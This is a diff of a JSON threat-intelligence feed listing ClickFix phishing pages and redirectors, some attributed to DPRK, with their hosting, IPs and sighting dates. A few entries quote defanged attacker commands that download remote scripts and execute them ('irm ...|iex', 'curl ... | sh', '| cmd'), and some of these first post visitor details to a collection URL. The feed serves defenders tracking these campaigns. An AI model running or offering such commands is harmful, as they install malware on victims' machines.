@@ -74845,7 +74734,7 @@
      "asn": "AS132692",
      "org": "GLOBICOMLIMITED-AS-AP - GlobiCom Limited, NZ",
      "first_seen": "2026-11-19",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -74853,7 +74742,7 @@
      "host": "www.colourdesignmasterpainters.co.nz",
      "status": "online",
      "first_seen": "2026-11-19",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": "dprk",
@@ -75629,24 +75518,24 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "2a02:4780:44:5f08:6689:520b:3228:da08",
+   "ip": "92.113.23.152",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
    "country": "DE",
    "ips": [
+    {
+     "ip": "92.113.23.152",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-30"
+    },
     {
      "ip": "2a02:4780:44:5f08:6689:520b:3228:da08",
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-11-28",
      "last_seen": "2026-11-30"
-    },
-    {
-     "ip": "92.113.23.152",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
     },
     {
      "ip": "2a02:4780:43:4a1c:fd05:4eb0:41fa:7669",
@@ -77094,7 +76983,7 @@
    "role": "Phishing page",
    "status": "offline",
    "first_seen": "2026-11-25",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-26",
    "offline_since": "2026-11-26",
    "url": "https://constanzaexclusive.com/",
@@ -77112,7 +77001,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -77120,7 +77009,7 @@
      "host": "constanzaexclusive.com",
      "status": "offline",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -81846,7 +81735,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-10-18",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://cruisevacationhq.com/",
@@ -81864,7 +81753,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-10-18",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     },
     {
      "ip": "141.193.213.11",
@@ -81879,7 +81768,7 @@
      "host": "cruisevacationhq.com",
      "status": "online",
      "first_seen": "2026-10-18",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -84693,7 +84582,7 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "2606:4700:3035::ac43:999b",
+   "ip": "188.114.96.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
@@ -84706,18 +84595,18 @@
      "last_seen": "2026-11-30"
     },
     {
-     "ip": "2606:4700:3035::ac43:999b",
+     "ip": "188.114.96.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
      "last_seen": "2026-11-30"
     },
     {
-     "ip": "188.114.96.3",
+     "ip": "2606:4700:3035::ac43:999b",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     },
     {
      "ip": "188.114.97.3",
@@ -90766,7 +90655,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-15",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://desrecettesfaciles.com/",
@@ -90784,7 +90673,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     },
     {
      "ip": "191.101.104.17",
@@ -90806,7 +90695,7 @@
      "host": "desrecettesfaciles.com",
      "status": "online",
      "first_seen": "2026-11-15",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": "dprk",
@@ -92397,18 +92286,18 @@
    "country": null,
    "ips": [
     {
+     "ip": "172.67.183.224",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-30"
+    },
+    {
      "ip": "188.114.96.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-25",
      "last_seen": "2026-11-30"
-    },
-    {
-     "ip": "172.67.183.224",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
     },
     {
      "ip": "188.114.97.3",
@@ -92805,6 +92694,58 @@
     "interseq.at",
     "jscdncloude.beer",
     "id-verfied.boats"
+   ]
+  },
+  {
+   "indicator": "digital-tec.co.uk",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-11-30",
+   "last_seen": "2026-11-30",
+   "last_online": "2026-11-30",
+   "offline_since": null,
+   "url": "https://digital-tec.co.uk/",
+   "brand": null,
+   "product": null,
+   "hosting": "AS Team Blue Carrier Limited",
+   "dns": "lcn.com",
+   "ip": "5.134.9.101",
+   "asn": "AS34282",
+   "org": "UKNOC-AS Team Blue Carrier Limited, GB",
+   "country": "GB",
+   "ips": [
+    {
+     "ip": "5.134.9.101",
+     "asn": "AS34282",
+     "org": "UKNOC-AS Team Blue Carrier Limited, GB",
+     "first_seen": "2026-11-30",
+     "last_seen": "2026-11-30"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "digital-tec.co.uk",
+     "status": "online",
+     "first_seen": "2026-11-30",
+     "last_seen": "2026-11-30"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "irm 'codes-veri[.]beer/[id]'|iex"
+   ],
+   "connects_to": [
+    "codes-veri.beer"
+   ],
+   "lure_from": [
+    "authshipup.net",
+    "runtimerailbit.com",
+    "servicestatlab.com"
    ]
   },
   {
@@ -93209,9 +93150,9 @@
    "campaign": null,
    "role": "Phishing page",
    "status": "online",
-   "first_seen": "2026-11-27",
+   "first_seen": "2026-11-02",
    "last_seen": "2026-11-30",
-   "last_online": "2026-11-29",
+   "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://digitalshorts.com/",
    "brand": null,
@@ -93220,14 +93161,14 @@
    "dns": "inmotionhosting.com",
    "ip": "209.182.193.100",
    "asn": "AS22611",
-   "org": "InMotion Hosting, Inc.",
+   "org": "INMOTION - InMotion Hosting, Inc., US",
    "country": "US",
    "ips": [
     {
      "ip": "209.182.193.100",
      "asn": "AS22611",
-     "org": "InMotion Hosting, Inc.",
-     "first_seen": "2026-11-27",
+     "org": "INMOTION - InMotion Hosting, Inc., US",
+     "first_seen": "2026-11-02",
      "last_seen": "2026-11-30"
     }
    ],
@@ -93235,7 +93176,7 @@
     {
      "host": "digitalshorts.com",
      "status": "online",
-     "first_seen": "2026-11-27",
+     "first_seen": "2026-11-02",
      "last_seen": "2026-11-30"
     }
    ],
@@ -93243,21 +93184,21 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=8cd29cbb-ba83-463d-81e5-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fdigitalshorts.com%2F&os=Mac%2015&lastVisitAt=2026-11-29T20%3A01%3A04.385Z&lastShellAt=2026-11-29T20%3A01%3A04.385Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=1c51d7f1-fc0c-4f1e-b7f0-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fdigitalshorts.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-29T19%3A47%3A25.927Z\"\" -d \"\"lastShellAt=2026-11-29T19%3A47%3A25.927Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=2c1aa469-6d72-48e1-9c46-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fdigitalshorts.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T13%3A44%3A00.495Z\"\" -d \"\"lastShellAt=2026-11-28T13%3A44%3A00.495Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\"",
+    "curl -sL -d \"id=a4437015-eec1-40c1-bf6b-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fdigitalshorts.com%2F&os=Mac%2015&lastVisitAt=2026-11-22T13%3A49%3A59.099Z&lastShellAt=2026-11-22T13%3A49%3A59.099Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
    ],
    "connects_to": [
     "fingerprint-veri.info",
     "softify.lat"
    ],
    "lure_from": [
-    "browse-login.info",
-    "codes-veri.beer",
     "codes.browse-cdn.beer",
     "browse-nnccodes.beer",
     "browse-cloud.codes",
     "img-codes-cloude.info",
-    "ncheck-brows.beer"
+    "ncheck-brows.beer",
+    "codes-veri.beer",
+    "browse-login.info"
    ]
   },
   {
@@ -94515,7 +94456,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-25",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://dockandcourt.com/",
@@ -94533,7 +94474,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -94541,7 +94482,7 @@
      "host": "dockandcourt.com",
      "status": "online",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -97141,7 +97082,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-25",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://drmanishavijayvargiya.in/",
@@ -97159,7 +97100,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -97167,7 +97108,7 @@
      "host": "drmanishavijayvargiya.in",
      "status": "online",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -97953,7 +97894,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-25",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://drzahraparvizi.at/",
@@ -97971,7 +97912,7 @@
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -97979,7 +97920,7 @@
      "host": "drzahraparvizi.at",
      "status": "online",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -102635,7 +102576,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-26",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://effectsaesthetics.com/",
@@ -102653,7 +102594,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -102661,7 +102602,7 @@
      "host": "effectsaesthetics.com",
      "status": "online",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -103365,7 +103306,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-01",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://ekstrabud.eu/",
@@ -103383,7 +103324,7 @@
      "asn": "AS203417",
      "org": "LHPL LH.pl Sp. z o.o., PL",
      "first_seen": "2026-11-01",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -103391,7 +103332,7 @@
      "host": "ekstrabud.eu",
      "status": "online",
      "first_seen": "2026-11-01",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": "dprk",
@@ -107850,7 +107791,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-01",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://www.erikarenealarsen.com/",
@@ -107868,7 +107809,7 @@
      "asn": "AS31898",
      "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
      "first_seen": "2026-11-01",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -107876,7 +107817,7 @@
      "host": "www.erikarenealarsen.com",
      "status": "online",
      "first_seen": "2026-11-01",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -108414,11 +108355,18 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "172.67.148.28",
+   "ip": "104.21.55.125",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
+    {
+     "ip": "104.21.55.125",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-30"
+    },
     {
      "ip": "172.67.148.28",
      "asn": "AS13335",
@@ -108427,18 +108375,11 @@
      "last_seen": "2026-11-30"
     },
     {
-     "ip": "104.21.55.125",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
-    },
-    {
      "ip": "2606:4700:3035::6815:377d",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -109276,7 +109217,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-02",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://www.europackaging.it/",
@@ -109294,7 +109235,7 @@
      "asn": "AS8816",
      "org": "Metrolink S.R.L.",
      "first_seen": "2026-11-02",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -109302,7 +109243,7 @@
      "host": "www.europackaging.it",
      "status": "online",
      "first_seen": "2026-11-02",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -109897,7 +109838,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-16",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://evidance.com.br/",
@@ -109915,7 +109856,7 @@
      "asn": "AS31898",
      "org": "Oracle Corporation",
      "first_seen": "2026-11-16",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -109923,7 +109864,7 @@
      "host": "evidance.com.br",
      "status": "online",
      "first_seen": "2026-11-16",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -110256,24 +110197,24 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "2a02:4780:43:e47d:429b:f9c9:207e:a053",
+   "ip": "2a02:4780:44:aea1:723f:e131:755b:1b51",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
    "country": "DE",
    "ips": [
+    {
+     "ip": "2a02:4780:44:aea1:723f:e131:755b:1b51",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-30"
+    },
     {
      "ip": "2a02:4780:43:e47d:429b:f9c9:207e:a053",
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-11-28",
      "last_seen": "2026-11-30"
-    },
-    {
-     "ip": "2a02:4780:44:aea1:723f:e131:755b:1b51",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
     },
     {
      "ip": "2a02:4780:43:1407:d706:dd17:4045:ec14",
@@ -113240,24 +113181,24 @@
    "product": null,
    "hosting": "AS Infomaniak Network SA",
    "dns": "infomaniak.ch",
-   "ip": "2001:1600:4:13:1a66:daff:fe6e:5b8c",
+   "ip": "83.166.138.113",
    "asn": "AS29222",
    "org": "Infomaniak-AS Infomaniak Network SA, CH",
    "country": "CH",
    "ips": [
+    {
+     "ip": "83.166.138.113",
+     "asn": "AS29222",
+     "org": "Infomaniak-AS Infomaniak Network SA, CH",
+     "first_seen": "2026-10-18",
+     "last_seen": "2026-11-30"
+    },
     {
      "ip": "2001:1600:4:13:1a66:daff:fe6e:5b8c",
      "asn": "AS29222",
      "org": "Infomaniak-AS Infomaniak Network SA, CH",
      "first_seen": "2026-10-23",
      "last_seen": "2026-11-30"
-    },
-    {
-     "ip": "83.166.138.113",
-     "asn": "AS29222",
-     "org": "Infomaniak-AS Infomaniak Network SA, CH",
-     "first_seen": "2026-10-18",
-     "last_seen": "2026-11-29"
     }
    ],
    "hosts": [
@@ -115751,7 +115692,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-25",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://financialprostore.com/",
@@ -115769,7 +115710,7 @@
      "asn": "AS398787",
      "org": "GoDaddy.com, LLC",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -115777,7 +115718,7 @@
      "host": "financialprostore.com",
      "status": "online",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -117696,24 +117637,24 @@
    "product": null,
    "hosting": "IONOS",
    "dns": "IONOS",
-   "ip": "2001:8d8:100f:f000::200",
+   "ip": "217.160.0.123",
    "asn": "AS8560",
    "org": "IONOS-AS IONOS SE, DE",
    "country": "DE",
    "ips": [
+    {
+     "ip": "217.160.0.123",
+     "asn": "AS8560",
+     "org": "IONOS-AS IONOS SE, DE",
+     "first_seen": "2026-11-04",
+     "last_seen": "2026-11-30"
+    },
     {
      "ip": "2001:8d8:100f:f000::200",
      "asn": "AS8560",
      "org": "IONOS-AS IONOS SE, DE",
      "first_seen": "2026-10-26",
      "last_seen": "2026-11-30"
-    },
-    {
-     "ip": "217.160.0.123",
-     "asn": "AS8560",
-     "org": "IONOS-AS IONOS SE, DE",
-     "first_seen": "2026-11-04",
-     "last_seen": "2026-11-29"
     }
    ],
    "hosts": [
@@ -121969,11 +121910,11 @@
     "groverudder12.com",
     "t-trustrest.com",
     "fingerprint-veri.info",
+    "codes-veri.beer",
     "browse-cloud.codes",
     "trustchecknes.com",
     "ncheck-brows.beer",
-    "id-verfied.boats",
-    "jscdncloude.beer"
+    "id-verfied.boats"
    ],
    "lure_from": [
     "interseq.at",
@@ -122828,7 +122769,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-17",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://younes.fwh.is/",
@@ -122846,7 +122787,7 @@
      "asn": "AS34119",
      "org": "WILDCARD-AS Wildcard UK Limited, GB",
      "first_seen": "2026-11-27",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     },
     {
      "ip": "185.27.134.99",
@@ -122880,7 +122821,7 @@
      "host": "younes.fwh.is",
      "status": "online",
      "first_seen": "2026-11-27",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -124159,11 +124100,18 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.97.3",
+   "ip": "188.114.96.3",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
+    {
+     "ip": "172.67.150.153",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-30"
+    },
     {
      "ip": "188.114.96.3",
      "asn": "AS13335",
@@ -124179,25 +124127,18 @@
      "last_seen": "2026-11-30"
     },
     {
-     "ip": "2606:4700:3035::6815:1e34",
+     "ip": "2606:4700:3034::ac43:9699",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
      "last_seen": "2026-11-30"
     },
     {
-     "ip": "172.67.150.153",
+     "ip": "2606:4700:3035::6815:1e34",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
-    },
-    {
-     "ip": "2606:4700:3034::ac43:9699",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -125518,6 +125459,13 @@
    "country": null,
    "ips": [
     {
+     "ip": "172.67.213.208",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-30"
+    },
+    {
      "ip": "188.114.96.3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
@@ -125532,25 +125480,18 @@
      "last_seen": "2026-11-30"
     },
     {
-     "ip": "2606:4700:3030::6815:4331",
+     "ip": "2a06:98c1:3121::3",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
      "last_seen": "2026-11-30"
     },
     {
-     "ip": "172.67.213.208",
+     "ip": "2606:4700:3030::6815:4331",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
-    },
-    {
-     "ip": "2a06:98c1:3121::3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -128203,24 +128144,24 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "2a02:4780:43:a686:19:f948:cf13:fa37",
+   "ip": "92.113.23.42",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
    "country": "DE",
    "ips": [
+    {
+     "ip": "92.113.23.42",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-30"
+    },
     {
      "ip": "2a02:4780:43:a686:19:f948:cf13:fa37",
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-11-28",
      "last_seen": "2026-11-30"
-    },
-    {
-     "ip": "92.113.23.42",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
     },
     {
      "ip": "2a02:4780:43:29a1:e1e6:af86:97ea:2611",
@@ -130395,7 +130336,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-25",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://global1world.com/",
@@ -130413,7 +130354,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -130421,7 +130362,7 @@
      "host": "global1world.com",
      "status": "online",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -131638,18 +131579,18 @@
    "country": null,
    "ips": [
     {
-     "ip": "172.67.212.158",
+     "ip": "104.21.61.181",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
      "last_seen": "2026-11-30"
     },
     {
-     "ip": "104.21.61.181",
+     "ip": "172.67.212.158",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -134132,24 +134073,24 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "2a02:4780:84:3ef2:aa6e:e971:986c:7438",
+   "ip": "2a02:4780:43:c9fb:f44e:a458:f4d9:15cb",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-   "country": "LT",
+   "country": "DE",
    "ips": [
+    {
+     "ip": "2a02:4780:43:c9fb:f44e:a458:f4d9:15cb",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-11-30"
+    },
     {
      "ip": "2a02:4780:84:3ef2:aa6e:e971:986c:7438",
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-11-28",
      "last_seen": "2026-11-30"
-    },
-    {
-     "ip": "2a02:4780:43:c9fb:f44e:a458:f4d9:15cb",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-11-29"
     },
     {
      "ip": "92.113.23.3",
@@ -136575,7 +136516,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-24",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://gswiss.ch/",
@@ -136593,7 +136534,7 @@
      "asn": "AS8560",
      "org": "IONOS-AS IONOS SE, DE",
      "first_seen": "2026-11-24",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -136601,7 +136542,7 @@
      "host": "gswiss.ch",
      "status": "online",
      "first_seen": "2026-11-24",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": "dprk",
@@ -136629,7 +136570,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-28",
-   "last_seen": "2026-11-29",
+   "last_seen": "2026-11-30",
    "last_online": "2026-11-30",
    "offline_since": null,
    "url": "https://healthygrowth.gt.tc/",
@@ -136647,7 +136588,7 @@
      "asn": "AS34119",
      "org": "WILDCARD-AS Wildcard UK Limited, GB",
      "first_seen": "2026-11-28",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "hosts": [
@@ -136655,7 +136596,7 @@
      "host": "healthygrowth.gt.tc",
      "status": "online",
      "first_seen": "2026-11-28",
-     "last_seen": "2026-11-29"
+     "last_seen": "2026-11-30"
     }
    ],
    "actor": null,
@@ -146558,24 +146499,24 @@
    "product": null,
